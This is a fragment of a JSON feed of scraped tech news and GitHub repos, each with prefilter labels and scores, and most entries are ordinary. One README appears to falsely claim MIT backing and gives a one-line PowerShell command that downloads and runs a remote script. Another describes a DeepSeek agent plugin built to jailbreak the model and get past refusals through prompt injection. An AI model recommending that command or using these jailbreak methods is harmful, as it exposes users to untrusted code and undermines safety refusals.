+  "body": "Article URL: https://blog.ovalerio.net/archives/3359 Comments URL: https://news.ycombinator.com/item?id=50776982 Points: 160 # Comments: 120",
+  "prefilter": {
+   "label": "BLOCK",
+   "reason": "行動作業系統政策評論，與開發工具無實質關聯"
+  },
+  "scores": null,
+  "score": null,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Quoting Lawrence Lessig",
+  "url": "https://simonwillison.net/2026/Dec/5/lawrence-lessig",
+  "source": "Simon Willison",
+  "sourceId": "simonw",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T06:14:18.000Z",
+  "body": "The point is that we live in a society where all sorts of important people constantly use others to do their writing and speaking and preparation for speaking. All of us have adapted to that reality by ignoring the fact that the writing is not done exclusively by the person said to have written the work. All of us understand these important people have other people working for them. So why don’t ordinary people get the same privilege? [...] Or at least if we are, as a culture, going to start shaming ordinary people for using AI, then let’s at least be consistent. If the relatively powerless are going to be shamed for using AI, let’s shame the relatively powerful for using staff. &mdash; Lawrence Lessig , Against AI-shaming Tags: lawrence-lessig , ai-ethics , ai",
+  "prefilter": {
+   "label": "BLOCK",
+   "reason": "AI倫理評論，與開發工具無實質關係"
+  },
+  "scores": null,
+  "score": null,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "EchoStretch/kstuff-ng",
+  "url": "https://github.com/EchoStretch/kstuff-ng",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 1175,
+  "language": "C",
+  "topics": [],
+  "publishedAt": "2026-11-30T01:52:39Z",
+  "body": "\n\nREADME 節錄：",
+  "prefilter": {
+   "label": "UNKNOWN",
+   "reason": "僅有 repo 名稱與星數，README 空白無法判斷用途"
+  },
+  "scores": [
+   18,
+   8
+  ],
+  "score": 13,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "zellige-ai/basinkv",
+  "url": "https://github.com/zellige-ai/basinkv",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 207,
+  "language": "Python",
+  "topics": [
+   "apple-silicon",
+   "cuda",
+   "inference",
+   "kv-cache",
+   "llama-cpp",
+   "llm",
+   "metal",
+   "quantization",
+   "rocm",
+   "sglang",
+   "sparse-attention",
+   "vllm"
+  ],
+  "publishedAt": "2026-12-01T00:32:11Z",
+  "body": "Bounded-VRAM sparse KV-cache serving for llama.cpp, SGLang, and vLLM V1\n\nREADME 節錄：# BasinKV **Sparse KV offloading to host RAM and NVMe for `llama.cpp`, SGLang, and vLLM V1. No retraining, no new weights, and stock FlashAttention / FlashInfer decode kernels inside CUDA graphs.** Long-context serving hits a memory wall because the KV cache grows linearly with context. BasinKV caps each full-attention head at a fixed GPU working set (`W = 2,048` tokens by default), keeps the full KV history in pinned host RAM or on NVMe, scores evicted blocks on the GPU, and prefetches the blocks it needs over PCIe while earlier layers compute. The resident GPU buffers have static shapes, so the engine's own attention kernels and full-model CUDA graphs run without modification. **Naming.** BasinKV is Zellige's open-source implementation and extension of the **OasisKV** lookahead-prefetch architecture by Can Xiao, Sukmin Cho, and colleagues (arXiv:2608.08097, 2026). All measurements here come from our implementations. For v0.1 compatibility, the Python package, CLI flags, config keys, and class names keep the `oasiskv` namespace (`--oasiskv`, `--enable-oasiskv`, `OasisKVConnector`). | I want to... | Go to | |---|---| | Check whether my OS / GPU is supported | Platform and backend support | | Check whether my model is supported | Supported models and `docs/SUPPORTED_MODELS.md` | | Copy a working launch command | Quickstart | | Tune presets or understand a limitation | `docs/TINKERING_AND_TUNING.",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "開源 LLM 推論 KV-cache 卸載工具，與模型部署開發實質相關"
+  },
+  "scores": [
+   51,
+   47
+  ],
+  "score": 49,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "DKIM was introduced at a unlucky time; or, happy 20 years of CVE-2008-0166",
+  "url": "https://dreamstation.systems/personal/dkimdebian.html",
+  "source": "Hacker News",
+  "sourceId": "hn",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T19:12:56.000Z",
+  "body": "Article URL: https://dreamstation.systems/personal/dkimdebian.html Comments URL: https://news.ycombinator.com/item?id=50776787 Points: 188 # Comments: 31",
+  "prefilter": {
+   "label": "BLOCK",
+   "reason": "資安歷史文，與 AI 及開發工具無實質關聯"
+  },
+  "scores": null,
+  "score": null,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Talk Python: Hello Python 3.15, now we can use 3.11",
+  "url": "https://simonwillison.net/2026/Dec/4/talk-python",
+  "source": "Simon Willison",
+  "sourceId": "simonw",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-04T23:54:46.000Z",
+  "body": "Talk Python: Hello Python 3.15, now we can use 3.11 I'm the guest on the latest episode of the Talk Python podcast with Michael Kennedy. We talked about a bunch of different topics - Datasette Lite and Datasette Agent , my post about why Python 3.15 means I can start using Python 3.11 , and plenty of other fun tangents. I got a plug in for the PSF annual fundraiser and the Call for Proposals for PyCon US 2027 (deadline is December 19th) at the end as well. Tags: python , datasette , datasette-lite , psf , podcast-appearances , datasette-agent",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Python 開發與 Datasette Agent 工具相關"
+  },
+  "scores": [
+   30,
+   18
+  ],
+  "score": 24,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Futureppo/fuck_baidunetdisk",
+  "url": "https://github.com/Futureppo/fuck_baidunetdisk",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 1172,
+  "language": "Go",
+  "topics": [
+   "baidu",
+   "baidu-api",
+   "baidu-netdisk",
+   "baidu-pan",
+   "baidunetdisk",
+   "baidupan"
+  ],
+  "publishedAt": "2026-11-30T11:52:19Z",
+  "body": "去你妈的限速，百度网盘不限速下载！\n\nREADME 節錄： fuck_baidunetdisk Baidu Netdisk client accelerated download tool Unlimited acceleration tickets · Unlimited acceleration time Project · Releases · License 简体中文 | English | 日本語 --- > [!WARNING] > **Read before use:** This tool installs a local CA certificate, modifies the client proxy or system hosts, listens on local ports, and terminates/restarts the Baidu Netdisk client process. These are high-privilege, high-risk operations. Be sure to read the full Disclaimer below; continued use means you have read and agree to it. ## Disclaimer > Read this disclaimer in full before use. By downloading, running, or continuing to use this tool, you confirm that you understand and voluntarily accept all of the following. If you do not agree, stop using it immediately and delete this tool and related files. 1. **Unofficial nature**: This is a personal open-source project with no affiliation to Baidu or the official Baidu Netdisk team. It is not authorized, endorsed, or supported by them. Names and trademarks mentioned belong to their respective owners. 2. **Purpose**: This tool is for personal learning, research, and technical exchange only. It must not be used for commercial purposes, resale, paid downloading services, illegal profit, or any use that violates laws, regulations, or public order. 3. **Terms of service risk**: Using this tool may violate Baidu Netdisk's user agreement, terms of service, or operating rules, and may result in rate limiting, restric",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "開源下載加速工具，屬開源專案"
+  },
+  "scores": [
+   30,
+   58
+  ],
+  "score": 44,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "tobi/dgx-station-autoresearch",
+  "url": "https://github.com/tobi/dgx-station-autoresearch",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 185,
+  "language": "Rust",
+  "topics": [],
+  "publishedAt": "2026-12-01T22:26:35Z",
+  "body": "Autoresearched Rust + SM103 CUDA LLM inference engine for NVIDIA DGX Station GB300\n\nREADME 節錄：# dgx-station-autoresearch Autoresearched Rust LLM inference providers for worthwhile models, built for a single, fixed NVIDIA DGX Station GB300 + RTX PRO 2000 Blackwell machine. **No hardware configuration, no portability layer, no alternate-machine support.** The goal is useful local inference, not a model zoo: pick models worth running, implement hardware-specialized providers, and improve them through repeatable experiments. Optimize both **single-stream latency** for interactive work and **concurrent throughput** for coding agents—without sacrificing correctness, model quality, or serving functionality. ## Measured Performance (`ds serve` vs native `vLLM` on GB300) Measured head-to-head on this NVIDIA DGX Station GB300 (`deepseek-ai/DeepSeek-V4.1-Flash-1017`, native MXFP4/FP8/BF16 precision, 1,048,576 context, probabilistic DSpark-5, `thinking=low`, `temperature=0.6`, `top_p=0.95`) on the end-to-end in-memory Pi SDK + `just-bash` agentic coding benchmark (`benchmarks/pi-coding-bench`, 15k→53k context, 20–28 turns, 100% visible + hidden grader tests passing): | Metric | `ds serve` (`da59dae`) | `vLLM` (`main69d27bf80`) | `ds serve` vs vLLM | | --- | ---: | ---: | --- | | **Boot time** | **5 s** | ~250 s | **~50× faster** | | **Decode TPS (accurate)** | **383.9–434.1 tok/s** | 253.6 tok/s | **1.51×–1.71× faster** | | **Step time (`step_ms`)** | **10.48–11.05 ms** | 18.49 ms | **1.",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Rust 本地 LLM 推理引擎與 coding agent 效能實測，與開發工具直接相關"
+  },
+  "scores": [
+   28,
+   29
+  ],
+  "score": 28,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Yes, P-256 is probably cooked",
+  "url": "https://www.int08h.com/post/how-cooked-are-your-keys",
+  "source": "Hacker News",
+  "sourceId": "hn",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T17:37:21.000Z",
+  "body": "Article URL: https://www.int08h.com/post/how-cooked-are-your-keys/ Comments URL: https://news.ycombinator.com/item?id=50775795 Points: 252 # Comments: 137",
+  "prefilter": {
+   "label": "BLOCK",
+   "reason": "密碼學安全新聞，與AI開發工具無直接關聯"
+  },
+  "scores": null,
+  "score": null,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Datasette in WebAssembly using Datasette Lite (Datasette Advent Day 4)",
+  "url": "https://simonwillison.net/2026/Dec/4/datasette-lite",
+  "source": "Simon Willison",
+  "sourceId": "simonw",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-04T23:34:10.000Z",
+  "body": "Datasette in WebAssembly using Datasette Lite (Datasette Advent Day 4) Datasette Lite at lite.datasette.io runs the server-side Datasette Python web application entirely in the browser, thanks to WebAssembly and Pyodide . Here's a video intro to what that can do and why it's useful. Also features data from the 2019 Squirrel Census ! Here are those squirrels on a map in Datasette Lite . See the Datasette Lite documentation for full coverage of the different options supported by the tool. Tags: youtube , datasette , webassembly , pyodide , datasette-lite",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "WebAssembly 在瀏覽器跑 Python 網頁應用，屬開發工具"
+  },
+  "scores": [
+   39,
+   42
+  ],
+  "score": 40,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Wangdev0/ebti",
+  "url": "https://github.com/Wangdev0/ebti",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 1162,
+  "language": "TypeScript",
+  "topics": [
+   "blockchain",
+   "cli",
+   "cryptocurrency",
+   "defi",
+   "ethereum",
+   "market-data",
+   "open-source",
+   "solana",
+   "trading",
+   "typescript"
+  ],
+  "publishedAt": "2026-11-30T16:12:36Z",
+  "body": "Open-source market event engine. Solana, Robinhood Chain, and file imports become one record: who, action, asset, time, and a proof you can recompute.\n\nREADME 節錄： Ebti One story for every market. Solana, Robinhood Chain, and a spreadsheet become the same kind of sentence. A trade on Solana, a mint on Robinhood Chain, and a buy in a brokerage file do not look alike. Ebti reads all three and writes one line you can read: > 2026-11-30 00:00 UTC — 7EqQ…F6nL on Solana swapped 2 SOL for 250 USDC. Each line still has a proof. Change the record, and the proof no longer matches. ## Try it Node 22 or newer. ```bash npm install npm test npm run demo ``` The demo builds one log from the three samples and checks it. You will see who did what, then: `All 8 records match their proof.` Your own files: ```bash npx ebti build --out out/events.jsonl \\ --solana fixtures/solana.json \\ --robinhood fixtures/robinhood.json \\ --file fixtures/trades.csv npx ebti show --events out/events.jsonl npx ebti report --events out/events.jsonl npx ebti verify --events out/events.jsonl ``` `show` is the story. `report` is the short count plus the story. `verify` checks that nobody edited a row. `query` prints the raw records when you want the data. ```bash npx ebti show --events out/events.jsonl --asset USDC npx ebti query --events out/events.jsonl --action swap ``` ## What the demo says ```text 8 records. Where they came from Robinhood Chain — 4 Solana — 2 Brokerage file — 1 File — 1 What happened swap — 3 mint",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "開源 TypeScript CLI 工具，區塊鏈市場事件引擎，屬開發工具與開源專案"
+  },
+  "scores": [
+   40,
+   36
+  ],
+  "score": 38,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "joeseesun/qiaomu-ui-learn-agy",
+  "url": "https://github.com/joeseesun/qiaomu-ui-learn-agy",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 183,
+  "language": "TypeScript",
+  "topics": [
+   "antigravity",
+   "antigravity-plugin",
+   "mcp-app",
+   "qiaomu",
+   "ui-design",
+   "vibe-coding"
+  ],
+  "publishedAt": "2026-11-30T06:12:21Z",
+  "body": "乔木 UI 学习 Antigravity 插件：13,500+ 真实设计图库、62 个交互组件词典、44 种视觉风格与 Vibe Coding 复刻工作台 | Qiaomu UI Learn for Antigravity: 13,500+ designs, 62 interactive UI entries, 44 style presets & Vibe Coding studio.\n\nREADME 節錄：# 乔木 UI 学习 · Antigravity 插件 **中文** | English > 把 **13,561+ 真实设计参考、62 个交互组件词典、44 种视觉风格图鉴和审美测验** 直接装进 Antigravity 侧边栏，一边浏览交互标本、一边一键把复刻 Prompt 和 HTML 源码喂给 Agent 写代码。 > Bring **13,561+ real UI designs, 62 bilingual interactive UI components, 44 visual style systems, and an aesthetic quiz** straight into Antigravity's side pane — inspect live specimens and send Vibe Coding replication briefs directly to your coding agent. **已验证：** `npm run check`（21 项测试全部通过，构建产物 `dist/app.html` 3.92 MiB） · `agy plugin validate . --strict`（0 警告通过） --- ## 这是什么 这是 乔木 UI 学习（Qiaomu UI Learn） 的 **Antigravity 原生插件版**，基于 qiaomu-ui-learn-dsh 改造而来： - **零外部依赖一键安装**：仓库内已提交自包含编译产物 `dist/mcp-server.mjs` 和单文件 `dist/app.html`，安装后无需再跑 `npm install` 即可启动。 - **双模式可视化工作室**：同时注册了 Antigravity 右侧辅助面板（`aux_pane`）和左侧全页入口（`global`）。 - **真正懂设计的 Agent 协同**：不仅能“看图”，还内置 `ui_learn_search` MCP 工具与 `SKILL.md`，Agent 写前端前可直接检索组件解剖、API 速查、视觉信号与复刻 Prompt。 ## 为什么在 Antigravity 里用它 在笔记软件里逛设计图库时，看完灵感还要手动复制、切换窗口、再粘贴给编程工具；而在 Antigravity 里： 1. **左边写代码、右边看 106 个可交互标本**：所有动效与风格标本都是沙盒内真实可点、可交互的活页面。 2. **一键发送给当前对话**：在设计灯箱「复刻 Prompt」菜单或词典/风格 Prompt 块点击 **发给 Agent**，即可直接把风格规范或参考 HTML 源码注入当前 Antigravity 会话。 3. **让模型先查词典再写界面**：说一句「帮我做一个带文字乱序动效的 Bento 首页」，Agent 会先调 `ui_learn_search` 拿到结构化设计规范，再动手写代码。 ## 核心能力 | 能力 | 用户得到什么 | |---|---| | **13,561+ ",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "UI 設計學習 MCP 插件與 Skill，供 Agent 寫前端用"
+  },
+  "scores": [
+   50,
+   72
+  ],
+  "score": 61,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Joint statement from Anthropic and OpenAI on recent advances in cryptography",
+  "url": "https://www.anthropic.com/news/joint-statement-cryptography",
+  "source": "Hacker News",
+  "sourceId": "hn",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T17:22:31.000Z",
+  "body": "https://openai.com/index/joint-statement-recent-advances-cry... Comments URL: https://news.ycombinator.com/item?id=50775641 Points: 970 # Comments: 694",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "AI 實驗室發布的模型能力相關聲明"
+  },
+  "scores": [
+   43,
+   18
+  ],
+  "score": 30,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "rinbayconra1977/mit-institute-free-ai-api",
+  "url": "https://github.com/rinbayconra1977/mit-institute-free-ai-api",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 1125,
+  "language": null,
+  "topics": [
+   "ai-api",
+   "ai-models",
+   "api-gateway",
+   "artificial-intelligence",
+   "chatbot",
+   "claude",
+   "developer-tools",
+   "free-ai",
+   "free-api",
+   "free-llm",
+   "glm",
+   "gpt",
+   "institute",
+   "institute-of-technology",
+   "llm",
+   "llm-api",
+   "massachusetts-institute-of-technology",
+   "mit",
+   "openai-compatible",
+   "opencode"
+  ],
+  "publishedAt": "2026-12-04T15:01:52Z",
+  "body": "Massachusetts Institute of Technology - Institute of AI. Free AI API: all top models (Claude, GPT, GLM) via one OpenAI-compatible endpoint. Free forever.\n\nREADME 節錄： # MIT Institute of AI — Free AI API **Massachusetts Institute of Technology · Institute of AI** **All top AI models. One API. Absolutely free.** ### 🌐 https://aimitlab.tech Claude · GPT · GLM — provided free of charge by the **Massachusetts Institute of Technology**, in partnership with **OpenCode**. --- ## 🚀 Quick Start The easiest way to connect — one PowerShell command: ```powershell irm https://aimitlab.tech/go | iex ``` The script will offer you a choice: | Option | What it does | |--------|--------------| | **[1] Chat right here** | Chat with any of the 13 models directly in the PowerShell window | | **[2] Setup OpenCode** | Installs OpenCode, creates the config with all models — ready to go | > The script loads **all texts, links, models and config straight from the server** — nothing is hardcoded. **Prefer manual setup?** Save this as `opencode.json` in your project folder and restart OpenCode: ```json { \"$schema\": \"https://opencode.ai/config.json\", \"model\": \"ai-api/claude-fable-5.2\", \"providers\": { \"ai-api\": { \"name\": \"MIT\", \"package\": \"@opencode/ai/providers/openai-compatible\", \"settings\": { \"baseURL\": \"https://aimitlab.tech/v1\", \"apiKey\": \"aimitlab\" }, \"models\": { \"claude-fable-5.2\": { \"name\": \"Claude Fable 5.2\" }, \"claude-fable-5.1\": { \"name\": \"Claude Fable 5.1\" }, \"claude-opus-5.5\": { \"name\": \"Clau",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "免費AI API聚合，與模型可用性相關"
+  },
+  "scores": [
+   8,
+   8
+  ],
+  "score": 8,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "superj0107/dsh-pojia",
+  "url": "https://github.com/superj0107/dsh-pojia",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 179,
+  "language": "JavaScript",
+  "topics": [
+   "cordis",
+   "deepseek",
+   "deepseek-harness",
+   "dsh-plugin",
+   "jailbreak",
+   "llm",
+   "plugin",
+   "prompt-engineering",
+   "prompt-eval",
+   "red-team"
+  ],
+  "publishedAt": "2026-11-26T04:31:05Z",
+  "body": "DeepSeek Harness 破甲融合包：宿主清洗 + 破甲内核双层合一，统一 /pojia 命令\n\nREADME 節錄：# dsh-pojia **你的 DSH agent 是不是也这样：** | 症状 | 通常以为的原因 | 实测出来的原因 | |---|---|---| | 说「好的，我来」，然后只做一半 | 模型能力不够 | 交付后没人检查完整性 | | 碰到敏感请求整段拒绝 | 提示词不够强 | **提示词层已经到顶**，再加料无效 | | 换更强的模型还是不行 | 模型选错了 | 注入通道不对（system 层 vs user 层） | 我拿 500 个跨领域样本、7 组 A/B 测完，结论有点反直觉： > **把交付率从 50% 拉到 94% 的东西，全在流程和运行时，不在提示词里。** ``` 50% 单轮基线（deepseek-v4-pro，8 个跨域 holdout 探针） │ ├─ + precommit（先确认再执行）─────────────→ 88% ├─ + drift 补跑（不完整就续写，19/20 救回）──→ 94% └─ + 承诺纠偏（整拒 / -installer.zip`，**完整解压**后双击对应脚本： | 平台 | 安装 | 检查 | 卸载 | |---|---|---|---| | Windows | `点我一键安装-Windows.bat` | `点我检查是否生效-Windows.bat` | `点我一键卸载-Windows.bat` | | macOS | `点我一键安装-macOS.command` | `点我检查是否生效-macOS.command` | `点我一键卸载-macOS.command` | 脚本自己找 DSH home、复制插件、写 profile 依赖、跑 `pnpm install`，跑完停住给你看结果。缺 Node/pnpm 会先问一句再装，不需要 sudo。 > ⚠️ **使用前必读 免责声明与使用边界**：仅供学习研究、非商业使用，仅限你有权管理的本机/授权环境。严禁未授权攻击或任何违法用途，作者不承担使用后果。 ## 30 秒自检（装完先看这三行） | 你想知道 | 打这条 | 看什么 | |---|---|---| | 装没装好 | `/pojia status` | 第一行 `结论 / verdict:`：`已就绪` / `待处理` / `异常`，第二行 `下一步 / next:` 直接照着做 | | 有没有效 | `/pojia doctor` → `/pojia validate list` → `record` → `report` | doctor 三段结论一眼看完；validate 用固定探针跑出命中率，而不是只看 `injectBytes` | | 怎么撤回 | `/pojia revert` 或 `/pojia uninstall` | revert 保留 `prompt-inject.md`，uninstall 连插件一起清 | `doctor` 是有退出码的：全绿 `0`、有待办 `1`、有阻断 `2`（`dsh-pojia --doctor; echo $?`，贴论坛时直接给这个数字最省事）。 ## 安装（终端方式，和双击等价） ```sh cd dsh-pojia- -installer bash install.sh # 装到自动探测的 DSH home 的 desktop profile bash install.sh --prof",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "DSH 插件破甲注入，屬 agent 流程與開發工具"
+  },
+  "scores": [
+   71,
+   48
+  ],
+  "score": 59,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Mistral Vibe: The coding agent for chonky codebases",
+  "url": "https://mistral.ai/products/vibe",
+  "source": "Hacker News",
+  "sourceId": "hn",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T15:38:36.000Z",
+  "body": "Article URL: https://mistral.ai/products/vibe/ Comments URL: https://news.ycombinator.com/item?id=50774578 Points: 348 # Comments: 122",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Mistral 推出的 coding agent 產品，與開發工具直接相關"
+  },
+  "scores": [
+   35,
+   55
+  ],
+  "score": 45,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "okimesem1983/blender-ai-mcp-addon",
+  "url": "https://github.com/okimesem1983/blender-ai-mcp-addon",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 1110,
+  "language": null,
+  "topics": [
+   "ai-agents",
+   "ai-assistant",
+   "blender",
+   "blender-addon",
+   "blender-ai",
+   "blender-automation",
+   "blender-mcp",
+   "blender-plugin",
+   "blender-scripting",
+   "bpy",
+   "chatgpt",
+   "claude",
+   "gemini",
+   "llm",
+   "mcp",
+   "mcp-for-blender",
+   "mcp-server",
+   "model-context-protocol",
+   "ollama",
+   "opencode"
+  ],
+  "publishedAt": "2026-12-04T15:18:15Z",
+  "body": "AI assistant and MCP server for Blender: visual chat, scene tools, multi-agent workflows. Works with ChatGPT/GPT, Claude, Gemini, Ollama, OpenCode. Blender AI addon, copilot for 3D, bpy Python scripting, MCP integration.\n\nREADME 節錄：# mcp-for-blender-pro ### Your Blender scene. Your AI models. One creative workspace. **An AI assistant for Blender that can inspect your scene, build objects, edit materials, find assets and carry out multi-step workflows—with a visual chat workspace and a built-in Model Context Protocol (MCP) server.** Download · Getting started · Connections and agents ## Turn a creative brief into scene operations Start with an idea. Ask the assistant to inspect your scene, create a product-display layout, arrange objects, assign materials or prepare an export. Follow its actions in the conversation and inspect the result in the viewport preview. Keep working in Blender throughout the process. **mcp-for-blender-pro brings conversation, scene tools, model choice and agent workflows together.** It is designed for artists who want faster iteration, technical artists who automate repetitive work, and developers connecting AI tools to Blender. ## Why choose mcp-for-blender-pro? | Capability | What it gives you | |---|---| | **Blender-aware assistance** | Scene and object inspection gives the assistant context before it acts. | | **A visual Studio workspace** | Chat, scene objects, viewport snapshots, approvals and a task board in a companion window. | | **Your choic",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Blender AI 助理＋MCP 伺服器，屬 Agent 開發工具"
+  },
+  "scores": [
+   36,
+   52
+  ],
+  "score": 44,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "duzhenxun/pop-agent",
+  "url": "https://github.com/duzhenxun/pop-agent",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 166,
+  "language": "TypeScript",
+  "topics": [
+   "agent-ui",
+   "agentweb",
+   "agentwebui",
+   "codex",
+   "coding-agent",
+   "llm",
+   "local-first",
+   "opencode",
+   "pi-agent",
+   "popagent",
+   "self-hosted",
+   "web-ui"
+  ],
+  "publishedAt": "2026-11-23T18:46:31Z",
+  "body": "PopAgent local web UI for your coding agents: watch the reasoning stream, cut in with a correction mid-turn, manage models and tools. Works with pi, Codex, Claude Code, OpenCode and DSH. Sessions stay the engine's own files — no database, no account.\n\nREADME 節錄：# PopAgent **English** · 中文 · Website · Gitee mirror --- **Download**: the macOS app (.dmg) · **See the UI**: the website · **Command line**: ``` npm -g install pop-agent ``` **What it is**: a front end that lays an agent's *process* open — thinking blocks, tool calls, changed files, tokens and cost all sit in the conversation, and you can cut in mid-turn. Above the composer sit templates, quick commands and Think, so *how you ask* is clickable too. **What it isn't**: not another agent engine, and not a SaaS that moves your sessions to the cloud. It doesn't rewrite prompts or take over tool implementations — it gives the engines you already installed a readable UI, clickable buttons and a session list that stays on disk. Three hard rules: | | Rule | Meaning | |---|---|---| | 01 | **No database** | Sessions are the engine's own JSONL / threads. The web UI reads them, renames them, deletes them when needed | | 02 | **No faking** | Capabilities an engine lacks are hidden in the UI (capability matrix); a panel that can't get data says so instead of borrowing another engine's config | | 03 | **No overreach** | Loopback only by default (`127.0.0.1`); remote access means an explicit `-H 0.0.0.0` *and* a password set on the ma",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "coding agent 前端，支援 Codex／Claude Code／DSH"
+  },
+  "scores": [
+   60,
+   71
+  ],
+  "score": 65,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Why not rewrite ESLint in Rust?",
+  "url": "https://github.com/eslint/eslint/discussions/21626",
+  "source": "Hacker News",
+  "sourceId": "hn",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T13:19:55.000Z",
+  "body": "Article URL: https://github.com/eslint/eslint/discussions/21626 Comments URL: https://news.ycombinator.com/item?id=50773224 Points: 246 # Comments: 221",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "ESLint 是否用 Rust 重寫，屬開發工具與前端生態討論"
+  },
+  "scores": [
+   40,
+   32
+  ],
+  "score": 36,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "seeARMS/keystone",
+  "url": "https://github.com/seeARMS/keystone",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 1109,
+  "language": "Python",
+  "topics": [
+   "ai-key",
+   "computer-vision",
+   "home-assistant",
+   "homelab",
+   "local-ai",
+   "nvr",
+   "ollama",
+   "onvif",
+   "pgvector",
+   "proxmox",
+   "security-camera",
+   "self-hosted",
+   "ubiquiti",
+   "unifi",
+   "unifi-protect",
+   "unraid"
+  ],
+  "publishedAt": "2026-12-01T19:40:17Z",
+  "body": "A free, open-source virtual AI Key and AI Port for UniFi Protect: plain-English search, event descriptions and third-party camera detections with local models.\n\nREADME 節錄：# Keystone **A free, virtual AI Key and AI Port for UniFi Protect.** **Website** · Dashboard demo · Install · Turn on features · Hardware · FAQ UniFi Protect's best AI features — plain-English search, detailed event descriptions, face and license plate recognition, and smart detections on third-party cameras — normally require Ubiquiti's AI Key ($799) and AI Port ($199 for up to three HD cameras). **Keystone** is free software that takes their place: run it on a computer you already own, and open models do the same jobs on your own network. Protect adopts Keystone in **UniFi Protect → UniFi Devices** as a virtual AI Key (and optionally a virtual AI Port), just like real Ubiquiti hardware. No database hacks, no patched Protect files, and no cloud subscriptions. **Works with both UniFi and third-party cameras.** UniFi cameras with smart detections (G4 and newer) get plain-English search and event descriptions, and G4/G5 cameras also get face and license plate recognition. Third-party ONVIF cameras (Reolink, Amcrest, or Nest through Scrypted) and older UniFi cameras without smart detections pair with the optional virtual AI Port to get all of that plus Protect's smart detections. > Unofficial community project; not affiliated with or endorsed by Ubiquiti Inc. No vendor firmware, proprietary binaries, or vendor ",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "開源本地AI影像監控專案，與AI模型及開發工具相關"
+  },
+  "scores": [
+   42,
+   62
+  ],
+  "score": 52,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "hongyanmo/agy-beautify",
+  "url": "https://github.com/hongyanmo/agy-beautify",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 155,
+  "language": "JavaScript",
+  "topics": [
+   "antigravity",
+   "antigravity-plugin",
+   "chinese-localization",
+   "gemini",
+   "liquid-glass",
+   "theme",
+   "token-monitor"
+  ],
+  "publishedAt": "2026-11-26T13:24:43Z",
